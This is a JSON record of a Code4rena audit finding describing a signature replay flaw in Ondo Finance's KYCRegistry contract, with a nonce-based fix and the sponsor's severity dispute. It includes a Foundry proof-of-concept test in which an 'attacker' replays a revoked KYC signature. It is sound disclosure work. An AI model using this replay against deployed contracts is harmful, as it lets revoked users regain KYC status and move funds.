@@ -1,0 +1,134 @@
+{
+  "assignment": {
+    "category": "signature",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "signature.replay_attack"
+    ],
+    "subcategory": "replay_attack"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\nThe KYCRegistry contract uses signatures to grant KYC status to the users using the `addKYCAddressViaSignature` function.\n\nHowever this function does not prevent replaying of signatures in the case where KYC status was revoked from a user.\n\n```solidity\n  function addKYCAddressViaSignature( ... ) external {\n    require(v == 27 || v == 28, \"KYCRegistry: invalid v value in signature\");\n    require(\n      !kycState[kycRequirementGroup][user],\n      \"KYCRegistry: user already verified\"\n    );\n    require(block.timestamp <= deadline, \"KYCRegistry: signature expired\");\n    bytes32 structHash = keccak256(\n      abi.encode(_APPROVAL_TYPEHASH, kycRequirementGroup, user, deadline)\n    );\n\n    bytes32 expectedMessage = _hashTypedDataV4(structHash);\n\n    address signer = ECDSA.recover(expectedMessage, v, r, s);\n    _checkRole(kycGroupRoles[kycRequirementGroup], signer);\n\n    kycState[kycRequirementGroup][user] = true;\n    // ...\n  }\n```\n\nThis function could be exploited in the case when these conditions are true:\n\n*   KYC status was granted to user using a signature with validity up to `deadline`.\n*   Before the `deadline` was passed, the KYC status of user was revoked using the `removeKYCAddresses` function.\n\nIn the abovementioned conditions, the malicious user can submit the original signature again to the `addKYCAddressViaSignature` function which will forcefully grant the KYC status to the malicious user again.\n\nIt should also be noted that due to this bug until the deadline has passed, the privileged accounts cannot revoke the KYC status of a KYC granted user. This can result in unwanted moving of funds by the user in/out of Ondo protocol.\n\n### Proof of Concept\n\nTest file created `BugTest.t.sol` and was run by ` forge test --mp ./forge-tests/BugTest1.t.sol  `\n\n```solidity\npragma solidity 0.8.16;\n\nimport \"forge-std/Test.sol\";\nimport \"forge-std/Vm.sol\";\n\nimport \"contracts/cash/kyc/KYCRegistry.sol\";\n\ncontract SanctionsList {\n    function isSanctioned(address) external pure returns (bool) {\n        return false;\n    }\n}\nstruct KYCApproval {\n    uint256 kycRequirementGroup;\n    address user;\n    uint256 deadline;\n}\n\ncontract BugTest1 is Test {\n    bytes32 APPROVAL_TYPEHASH;\n    bytes32 DOMAIN_SEPARATOR;\n    KYCRegistry registry;\n\n    address admin;\n    address kycAgent;\n    uint256 kycAgentPrivateKey = 0xB0B;\n    address attacker;\n\n    function setUp() public {\n        admin = address(0xad);\n        attacker = address(0xbabe);\n        kycAgent = vm.addr(kycAgentPrivateKey);\n        registry = new KYCRegistry(admin, address(new SanctionsList()));\n        APPROVAL_TYPEHASH = registry._APPROVAL_TYPEHASH();\n        DOMAIN_SEPARATOR = registry.DOMAIN_SEPARATOR();\n    }\n\n    function test_bug() public {\n        uint256 kycGroup = 1;\n        bytes32 kycGroupRole = \"0x01\";\n        vm.prank(admin);\n        registry.assignRoletoKYCGroup(kycGroup, kycGroupRole);\n        vm.prank(admin);\n        registry.grantRole(kycGroupRole, kycAgent);\n        vm.stopPrank();\n\n        uint256 deadline = block.timestamp + 1 days;\n        KYCApproval memory approval = KYCApproval({\n            kycRequirementGroup: kycGroup,\n            user: attacker,\n            deadline: deadline\n        });\n        bytes32 digest = getTypedDataHash(approval);\n        // KYC approval got signed with validity of 1 day\n        (uint8 v, bytes32 r, bytes32 s) = vm.sign(kycAgentPrivateKey, digest);\n\n        assertEq(registry.kycState(kycGroup, attacker), false);\n        assertEq(registry.getKYCStatus(kycGroup, attacker), false);\n\n        vm.prank(attacker);\n        registry.addKYCAddressViaSignature(kycGroup, attacker, deadline, v, r, s);\n\n        assertEq(registry.kycState(kycGroup, attacker), true);\n        assertEq(registry.getKYCStatus(kycGroup, attacker), true);\n\n        address[] memory toBeRemovedAddrs = new address[](1);\n        toBeRemovedAddrs[0] = attacker;\n        // KYC approval was removed\n        vm.prank(kycAgent);\n        registry.removeKYCAddresses(kycGroup, toBeRemovedAddrs);\n        vm.stopPrank();\n        assertEq(registry.getKYCStatus(kycGroup, attacker), false);\n\n        // KYC approval was granted again by replaying the original signature\n        vm.prank(attacker);\n        registry.addKYCAddressViaSignature(kycGroup, attacker, deadline, v, r, s);\n        assertEq(registry.kycState(kycGroup, attacker), true);\n        assertEq(registry.getKYCStatus(kycGroup, attacker), true);\n    }\n\n    function getStructHash(KYCApproval memory _approval) internal view returns (bytes32) {\n        return keccak256(abi.encode(APPROVAL_TYPEHASH, _approval.kycRequirementGroup, _approval.user, _approval.deadline));\n    }\n\n    function getTypedDataHash(KYCApproval memory _approval) public view returns (bytes32) {\n        return keccak256(abi.encodePacked(\"\\x19\\x01\", DOMAIN_SEPARATOR, getStructHash(_approval)));\n    }\n}\n```\n\n### Recommended Mitigation Steps\n\nA nonce mapping for message signers can be maintained; the value of which can be incremented for every successful signature validation.\n\n```solidity\nmapping(address => uint) private nonces;\n```\n\nA more detailed usage example can be found in OpenZeppelin's EIP-2612 implementation. \n\nhttps://github.com/OpenZeppelin/openzeppelin-contracts/blob/master/contracts/token/ERC20/extensions/ERC20Permit.sol#L90>\n\n**[ali2251 (Ondo Finance) disagreed with severity and commented](https://github.com/code-423n4/2023-01-ondo-findings/issues/187#issuecomment-1410643360):**\n > Timestamps prevent replay attacks. These timestamps are like 30 minutes long, so the attack is valid only within 30 minutes and we can change the timestamp to 5 minutes and then it becomes exteremely hard for this attack to happen. Within 5 minutes, a suer must add themselves, then Admin removed them, then they add themselves but once 5 minutes is over, the attacker can no longer add themselves and so the admin can just remove them after 5 minutes. It can be seen here that in tests we use 9 minutes: https://github.com/code-423n4/2023-01-ondo/blob/f3426e5b6b4561e09460b2e6471eb694efdd6c70/forge-tests/cash/registry/RegistrySignature.t.sol#L57\n\n**[Trust (judge) decreased severity to Medium](https://github.com/code-423n4/2023-01-ondo-findings/issues/187)**\n\n\n***\n\n",
+    "contest_id": "204",
+    "contest_link": "https://code4rena.com/contests/2023-01-ondo-finance-contest",
+    "contest_prize_txt": "$60,500 USDC",
+    "finders_count": 9,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 4,
+    "github_link": "https://github.com/code-423n4/2023-01-ondo-findings/issues/187",
+    "id": "6415",
+    "impact": "MEDIUM",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "csanuragjain"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Bauer"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "rbserver"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "immeas"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Tajobin"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "gzeon"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xjuicer"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "adriro"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "AkshaySrivastav"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Replay Attack"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "1059",
+    "protocol_name": "Ondo Finance",
+    "protocols_protocol": {
+      "name": "Ondo Finance",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Leveraged Farming"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "RWA"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquid Staking"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 4,
+    "read": false,
+    "report_date": {},
+    "slug": "m-04-kycregistry-is-susceptible-to-signature-replay-attack-code4rena-ondo-finance-ondo-finance-contest-git",
+    "source_link": "https://code4rena.com/reports/2023-01-ondo",
+    "sponsor_link": "https://twitter.com/OndoFinance",
+    "sponsor_name": "Ondo Finance",
+    "summary": "\nA bug has been reported in the KYCRegistry contract which uses signatures to grant KYC status to users. This bug can be exploited in the case where KYC status was granted to a user using a signature with validity up to a certain deadline and before the deadline was passed, the KYC status of the user was revoked using the `removeKYCAddresses` function. In this case, a malicious user can submit the original signature again to the `addKYCAddressViaSignature` function which will forcefully grant the KYC status to the malicious user again. This bug can also result in privileged accounts not being able to revoke the KYC status of a KYC granted user until the deadline has passed, leading to unwanted movement of funds by the user in/out of Ondo protocol.\n\nThe bug was tested using a test file called `BugTest.t.sol` which was run by `forge test --mp ./forge-tests/BugTest1.t.sol`. The test was successful in replicating the bug.\n\nRecommended mitigation steps for this bug include maintaining a nonce mapping for message signers which can be incremented for every successful signature validation. A more detailed usage example can be found in OpenZeppelin's EIP-2612 implementation.",
+    "title": "[M-04] KYCRegistry is susceptible to signature replay attack."
+  }
+}
